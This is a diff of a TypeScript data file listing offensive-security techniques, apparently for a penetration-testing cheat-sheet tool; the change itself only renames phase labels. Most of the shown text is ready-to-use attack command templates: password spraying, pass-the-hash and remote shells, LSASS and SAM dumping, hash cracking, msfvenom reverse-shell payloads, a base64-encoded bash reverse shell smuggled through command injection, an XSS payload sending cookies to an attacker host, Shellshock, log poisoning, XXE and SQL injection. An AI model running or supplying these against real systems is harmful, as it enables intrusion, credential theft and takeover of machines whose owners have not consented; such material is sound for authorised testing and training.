@@ -8949,7 +13477,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "smb-version-check",
     "title": "SMB Version & Signing Fingerprint (NetExec)",
-    "phase": "reconnaissance",
+    "phase": "recon",
     "commands": [
       {
         "cmd": "netexec smb {{TARGET}}"
@@ -9095,7 +13623,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "smb-pass-spray",
     "title": "SMB Password Spraying",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "netexec smb {{TARGET}} -u users.txt -p '{{PASSWORD|Summer2024!}}' --continue-on-success"
@@ -9131,7 +13659,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "smb-psexec-shell",
     "title": "Remote Command Execution via PsExec",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "impacket-psexec '{{DOMAIN|corp.local}}/{{USERNAME}}:{{PASSWORD}}@{{TARGET}}'"
@@ -9168,7 +13696,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "smtp-nmap-relay",
     "title": "SMTP Open Relay & Script Scan",
-    "phase": "reconnaissance",
+    "phase": "recon",
     "commands": [
       {
         "cmd": "nmap -p 25,465,587 --script smtp-open-relay,smtp-commands,smtp-enum-users -sV {{TARGET}}"
@@ -9228,7 +13756,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "smtp-send-email",
     "title": "Send Test Email / Internal Phish (swaks)",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "swaks --to {{USERNAME|admin}}@{{DOMAIN|corp.local}} --from it-support@{{DOMAIN|corp.local}} --server {{TARGET}} --body \"Please review attachment\" --attach /tmp/payload.pdf"
@@ -9257,7 +13785,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "snmp-brute-community",
     "title": "SNMP Community String Bruteforce (onesixtyone)",
-    "phase": "reconnaissance",
+    "phase": "recon",
     "commands": [
       {
         "cmd": "onesixtyone -c /usr/share/seclists/Discovery/SNMP/snmp-strings.txt {{TARGET}}"
@@ -9314,7 +13842,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "snmp-extend-rce",
     "title": "NET-SNMP-EXTEND Command Execution",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "snmpwalk -v2c -c {{COMMUNITY|public}} {{TARGET}} NET-SNMP-EXTEND-MIB::nsExtendObjects"
@@ -9342,7 +13870,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "ssh-banner-auth",
     "title": "SSH Banner & Supported Authentication Check",
-    "phase": "reconnaissance",
+    "phase": "recon",
     "commands": [
       {
         "cmd": "ssh -v -o PreferredAuthentications=none -o StrictHostKeyChecking=no root@{{TARGET}}"
@@ -9377,7 +13905,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "ssh-pass-spray",
     "title": "SSH Password Spraying (NetExec)",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "netexec ssh {{TARGET}} -u '{{USERNAME|admin}}' -p '{{PASSWORD}}' --continue-on-success"
@@ -9411,7 +13939,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "ssh-key-login",
     "title": "SSH Private Key Login",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "chmod 600 id_rsa && ssh -i id_rsa -o StrictHostKeyChecking=no {{USERNAME|root}}@{{TARGET}}"
@@ -9446,7 +13974,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "ssh-crack-key",
     "title": "Encrypted SSH Private Key Passphrase Cracking",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "ssh2john id_rsa > id_rsa.hash && john --wordlist=/usr/share/wordlists/rockyou.txt id_rsa.hash"
@@ -9508,7 +14036,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "unknown-raw-socket",
     "title": "Raw Socket Connection & Banner Grab (Netcat)",
-    "phase": "reconnaissance",
+    "phase": "recon",
     "commands": [
       {
         "cmd": "nc -nv -w 5 {{TARGET}} {{PORT|8978}}"
@@ -9532,7 +14060,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "unknown-http-probe",
     "title": "Plaintext HTTP Protocol Verification (curl)",
-    "phase": "reconnaissance",
+    "phase": "recon",
     "commands": [
       {
         "cmd": "curl -i -s -k \"http://{{TARGET}}:{{PORT|8978}}/\" -m 5"
@@ -9557,7 +14085,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "unknown-https-probe",
     "title": "HTTPS / TLS Handshake & SSL Certificate Inspection",
-    "phase": "reconnaissance",
+    "phase": "recon",
     "commands": [
       {
         "cmd": "curl -i -s -k \"https://{{TARGET}}:{{PORT|8978}}/\" -m 5"
@@ -9606,7 +14134,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "winrm-auth-check",
     "title": "WinRM Authentication & Access Check (NetExec)",
-    "phase": "reconnaissance",
+    "phase": "recon",
     "commands": [
       {
         "cmd": "netexec winrm {{TARGET}} -u '{{USERNAME}}' -p '{{PASSWORD}}'"
@@ -9634,7 +14162,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "winrm-evil-shell",
     "title": "Interactive PowerShell Shell (Evil-WinRM)",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "evil-winrm -i {{TARGET}} -u '{{USERNAME}}' -p '{{PASSWORD}}'"
@@ -9662,7 +14190,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "winrm-pth-shell",
     "title": "Pass-the-Hash WinRM Login",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "evil-winrm -i {{TARGET}} -u '{{USERNAME|Administrator}}' -H '{{HASH}}'"
@@ -9715,7 +14243,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "hash-crack-ntlm",
     "title": "Crack NTLM Hashes (SAM / LSASS - Mode 1000)",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "hashcat -m 1000 hashes.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best64.rule -O"
@@ -9739,7 +14267,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "hash-crack-netntlmv2",
     "title": "Crack NetNTLMv2 Hashes (Responder Capture - Mode 5600)",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "hashcat -m 5600 netntlmv2.txt /usr/share/wordlists/rockyou.txt -O"
@@ -9763,7 +14291,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "hash-crack-kerberoast",
     "title": "Crack Kerberoast TGS Hashes (Mode 13100)",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "hashcat -m 13100 kerberoast.hashes /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best64.rule -O"
@@ -9787,7 +14315,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "hash-crack-asrep",
     "title": "Crack AS-REP Roasting TGT Hashes (Mode 18200)",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "hashcat -m 18200 asrep.hashes /usr/share/wordlists/rockyou.txt -O"
@@ -9811,7 +14339,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "hash-crack-timeroast",
     "title": "Crack Timeroast MS-SNTP Hashes (Mode 31300)",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "hashcat -m 31300 timeroast.hashes /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best64.rule -O"
@@ -9836,7 +14364,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "hash-crack-shadow",
     "title": "Crack Linux /etc/shadow Hashes (SHA-512 $6$ - Mode 1800)",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "hashcat -m 1800 shadow.hashes /usr/share/wordlists/rockyou.txt -O"
@@ -9860,7 +14388,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "hash-crack-keepass",
     "title": "Crack KeePass Password Manager Database (keepass2john)",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "keepass2john database.kdbx > keepass.hash && hashcat -m 13400 keepass.hash /usr/share/wordlists/rockyou.txt -O"
@@ -9884,7 +14412,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "hash-crack-zip",
     "title": "Crack Encrypted ZIP & RAR Archives (zip2john / rar2john)",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "zip2john backup.zip > zip.hash && john --wordlist=/usr/share/wordlists/rockyou.txt zip.hash"
@@ -10351,7 +14879,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "linux-docker-escape",
     "title": "Privilege Escalation via Docker Group / Socket",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "docker run -v /:/mnt --rm -it alpine chroot /mnt sh"
@@ -10414,7 +14942,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "lolbas-win-execution",
     "title": "Windows Signed Binary Code Execution (Regsvr32 / Mshta)",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "regsvr32.exe /s /n /u /i:http://{{LHOST|10.10.14.2}}:8000/payload.sct scrobj.dll"
@@ -10461,7 +14989,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "win-backup-operators-sam",
     "title": "Backup Operators / SeBackupPrivilege SAM & SYSTEM Dump",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "reg save HKLM\\SAM C:\\Windows\\Temp\\sam.hive /y && reg save HKLM\\SYSTEM C:\\Windows\\Temp\\system.hive /y"
@@ -10484,7 +15012,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "win-dnsadmins-dll",
     "title": "DNSAdmins Group ServerLevelPluginDll Injection",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "dnscmd.exe {{TARGET}} /config /serverlevelplugindll \\\\{{LHOST|10.10.14.2}}\\share\\plugin.dll && sc.exe \\\\{{TARGET}} stop DNS && sc.exe \\\\{{TARGET}} start DNS"
@@ -10508,7 +15036,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "win-sedebug-lsass",
     "title": "SeDebugPrivilege Direct LSASS Memory Dump",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "procdump64.exe -accepteula -ma lsass.exe C:\\Windows\\Temp\\lsass.dmp"
@@ -10532,7 +15060,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "win-server-operators-service",
     "title": "Server Operators Service Reconfiguration",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "sc.exe config AppReadiness binPath= \"cmd.exe /c net localgroup Administrators {{USERNAME}} /add\" && sc.exe start AppReadiness"
@@ -10588,7 +15116,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "win-godpotato-exploit",
     "title": "Potato Exploit (SeImpersonatePrivilege -> SYSTEM)",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "GodPotato-NET4.exe -cmd \"cmd.exe /c whoami\""
@@ -10650,7 +15178,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "win-always-install-elevated",
     "title": "AlwaysInstallElevated Registry MSI Escalation",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST={{LHOST|10.10.14.2}} LPORT=4444 -f msi -o setup.msi && msiexec /quiet /qn /i setup.msi"
@@ -10680,7 +15208,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "api-kiterunner-fuzzing",
     "title": "API Route Discovery via Kiterunner & FFUF",
-    "phase": "reconnaissance",
+    "phase": "recon",
     "commands": [
       {
         "cmd": "kr scan http://{{TARGET}}:{{PORT|80}}/ -w /usr/share/kiterunner/routes-large.kite --max-connection-per-host 20; ffuf -u http://{{TARGET}}:{{PORT|80}}/FUZZ -w /usr/share/seclists/Discovery/Web-Content/api-endpoints.txt -mc 200,204,301,302,401,403"
@@ -10748,7 +15276,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "api-jwt-tampering-none-alg",
     "title": "JWT Algorithm None & Secret Key Cracking",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "jwt_tool {{JWT_TOKEN}} -X a; hashcat -m 16500 -a 0 '{{JWT_TOKEN}}' /usr/share/wordlists/rockyou.txt"
@@ -10783,7 +15311,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "api-bola-idor-testing",
     "title": "Broken Object Level Authorization (BOLA / IDOR)",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "curl -s -H 'Authorization: Bearer {{AUTH_TOKEN}}' http://{{TARGET}}:{{PORT|80}}/api/v1/users/1; curl -s -H 'Authorization: Bearer {{AUTH_TOKEN}}' http://{{TARGET}}:{{PORT|80}}/api/v1/users/2"
@@ -10816,7 +15344,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "logic-race-conditions-turbo",
     "title": "Race Condition / Concurrency Testing (Turbo Intruder)",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "python3 -c \"import requests, threading\ndef req(): requests.post('http://{{TARGET}}:{{PORT|80}}/api/redeem', json={'code':'DISCOUNT2026'}, headers={'Cookie':'{{SESSION_COOKIE}}'})\nthreads = [threading.Thread(target=req) for _ in range(30)]\nfor t in threads: t.start()\nfor t in threads: t.join()\""
@@ -10846,7 +15374,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "logic-2fa-otp-bruteforce",
     "title": "Two-Factor Authentication (2FA) OTP Bypass & Spraying",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "ffuf -u http://{{TARGET}}:{{PORT|80}}/verify-2fa -X POST -H 'Content-Type: application/json' -H 'Cookie: {{SESSION_COOKIE}}' -d '{\"otp\":\"FUZZ\"}' -w <(seq -w 0000 9999) -mc 200,302 -t 50"
@@ -10876,7 +15404,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "logic-parameter-price-tampering",
     "title": "Price & Negative Quantity Manipulation",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "curl -s -X POST http://{{TARGET}}:{{PORT|80}}/cart/add -H 'Content-Type: application/json' -H 'Cookie: {{SESSION_COOKIE}}' -d '{\"item_id\": 42, \"price\": 0.01, \"quantity\": 1}'"
@@ -10937,7 +15465,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "client-csrf-poc-generation",
     "title": "Cross-Site Request Forgery (CSRF) PoC",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "cat << 'EOF' > csrf_poc.html\n<html>\n  <body>\n    <h1>CSRF PoC</h1>\n    <form action=\"http://{{TARGET}}:{{PORT|80}}/api/email/change\" method=\"POST\">\n      <input type=\"hidden\" name=\"email\" value=\"attacker@evil.com\" />\n      <input type=\"submit\" value=\"Submit request\" />\n    </form>\n    <script>document.forms[0].submit();</script>\n  </body>\n</html>\nEOF\npython3 -m http.server 8000"
@@ -10967,7 +15495,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "client-websocket-cswsh",
     "title": "Cross-Site WebSocket Hijacking (CSWSH) & Injection",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "wscat -c ws://{{TARGET}}:{{PORT|80}}/ws/chat --header 'Origin: https://evil.com' --header 'Cookie: {{SESSION_COOKIE}}'"
@@ -11031,7 +15559,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "cms-tomcat-war-upload",
     "title": "Apache Tomcat Manager WAR Reverse Shell Deployment",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "msfvenom -p java/jsp_shell_reverse_tcp LHOST={{ATTACKER_IP}} LPORT=4444 -f war -o shell.war && curl -u '{{USERNAME|tomcat}}:{{PASSWORD|s3cret}}' -T shell.war \"http://{{TARGET}}:{{PORT|8080}}/manager/text/deploy?path=/shell&update=true\""
@@ -11063,7 +15591,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "cms-spring-boot-actuators",
     "title": "Spring Boot Actuator HeapDump & Env Exploitation",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "curl -s http://{{TARGET}}:{{PORT|8080}}/actuator/env; curl -s -O http://{{TARGET}}:{{PORT|8080}}/actuator/heapdump; strings heapdump | grep -iE 'password|secret|key' | head -n 40"
@@ -11096,7 +15624,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "cms-jenkins-script-console-rce",
     "title": "Jenkins Groovy Script Console Remote Code Execution",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "curl -s -X POST -u '{{USERNAME|admin}}:{{PASSWORD|admin}}' -d 'script=println+\"whoami\".execute().text' http://{{TARGET}}:{{PORT|8080}}/script"
@@ -11129,7 +15657,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "cmd-separator-test",
     "title": "Command Separator Discovery (; | && || `)",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "curl -s \"{{TARGET_URL}}/ping.php?ip=127.0.0.1%3Bid\""
@@ -11162,7 +15690,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "cmd-space-bypass",
     "title": "Space Filter Bypass via ${IFS}",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "curl -s \"{{TARGET_URL}}/ping.php?ip=127.0.0.1%3Bcat${IFS}/etc/passwd\""
@@ -11194,7 +15722,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "cmd-base64-exec",
     "title": "Base64 Encoded Payload Execution",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "curl -s \"{{TARGET_URL}}/ping.php?ip=127.0.0.1%3Becho${IFS}YmFzaCAtaSA+JiAvZGV2L3RjcC8xMC4xMC4xNC4yLzQ0NDQgMD4mMQ==|base64${IFS}-d|bash\""
@@ -11260,7 +15788,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "apps-tomcat-war-upload",
     "title": "Tomcat Manager Authenticated WAR File Upload",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "msfvenom -p java/jsp_shell_reverse_tcp LHOST={{LHOST|10.10.14.2}} LPORT=4444 -f war -o revshell.war && curl -u \"{{USERNAME|tomcat}}:{{PASSWORD|s3cret}}\" -T revshell.war \"{{TARGET_URL}}/manager/text/deploy?path=/revshell&update=true\" && curl -s \"{{TARGET_URL}}/revshell/\""
@@ -11293,7 +15821,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "apps-jenkins-groovy-rce",
     "title": "Jenkins Script Console Groovy Command Execution",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "curl -s -u \"{{USERNAME|admin}}:{{PASSWORD|password}}\" -d \"script=println+'whoami'.execute().text\" \"{{TARGET_URL}}/scriptText\""
@@ -11327,7 +15855,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "apps-shellshock-cgi",
     "title": "CGI Shellshock Remote Code Execution (CVE-2014-6271)",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "curl -H \"User-Agent: () { :; }; echo; echo; /bin/bash -c 'id; whoami'\" \"{{TARGET_URL}}/cgi-bin/test.cgi\""
@@ -11390,7 +15918,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "content-vhost-subdomain-fuzzing",
     "title": "Virtual Host (VHost) Discovery with Filtering",
-    "phase": "reconnaissance",
+    "phase": "recon",
     "commands": [
       {
         "cmd": "ffuf -u http://{{TARGET}}:{{PORT|80}}/ -H 'Host: FUZZ.{{DOMAIN|corp.local}}' -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-110000.txt -fs {{DEFAULT_404_SIZE|154}}"
@@ -11520,7 +16048,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "lfi-php-input",
     "title": "PHP Input Wrapper RCE (php://input)",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "curl -s -X POST --data \"<?php system('id; whoami'); ?>\" \"{{TARGET_URL}}/index.php?page=php://input\""
@@ -11552,7 +16080,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "lfi-apache-log-poison",
     "title": "Apache Access Log Poisoning RCE",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "nc -nv {{TARGET}} {{PORT|80}} -c \"GET <?php system(\\$_GET['c']); ?> HTTP/1.1\\r\\nHost: {{TARGET}}\\r\\n\\r\\n\" && curl -s \"{{TARGET_URL}}/index.php?page=/var/log/apache2/access.log&c=id\""
@@ -11584,7 +16112,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "http-whatweb",
     "title": "Web Technology & CMS Fingerprinting (WhatWeb)",
-    "phase": "reconnaissance",
+    "phase": "recon",
     "commands": [
       {
         "cmd": "whatweb -a 3 {{TARGET_URL}}"
@@ -11744,7 +16272,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "sqli-auth-bypass",
     "title": "Authentication Form SQL Bypass",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "curl -s -X POST -d \"username=admin' OR 1=1-- -&password=foo\" \"{{TARGET_URL}}/login.php\" -i"
@@ -11810,7 +16338,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "sqli-sqlmap-dump",
     "title": "Automated Database Dump (SQLMap)",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "sqlmap -u \"{{TARGET_URL}}/search.php?id=1\" --batch --dbs --dump"
@@ -11843,7 +16371,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "sqli-os-shell",
     "title": "SQLMap Interactive OS Shell Drop",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "sqlmap -u \"{{TARGET_URL}}/search.php?id=1\" --os-shell --batch"
@@ -11876,7 +16404,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "xss-cookie-stealer",
     "title": "Session Cookie Exfiltration Payload",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "nc -lvnp 8000 & curl -s -X POST -d \"comment=<script>fetch('http://{{LHOST|10.10.14.2}}:8000/?c='+document.cookie)</script>\" \"{{TARGET_URL}}/comment.php\""
@@ -11908,7 +16436,7 @@ export const TECHNIQUES: Technique[] = [
   {
     "id": "xxe-file-read",
     "title": "Classic Local File Disclosure (XXE)",
-    "phase": "exploitation",
+    "phase": "foothold",
     "commands": [
       {
         "cmd": "curl -s -X POST -H \"Content-Type: application/xml\" -d '<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY test SYSTEM \"file:///etc/passwd\">]><root><name>&test;</name></root>' \"{{TARGET_URL}}/api/xml\""
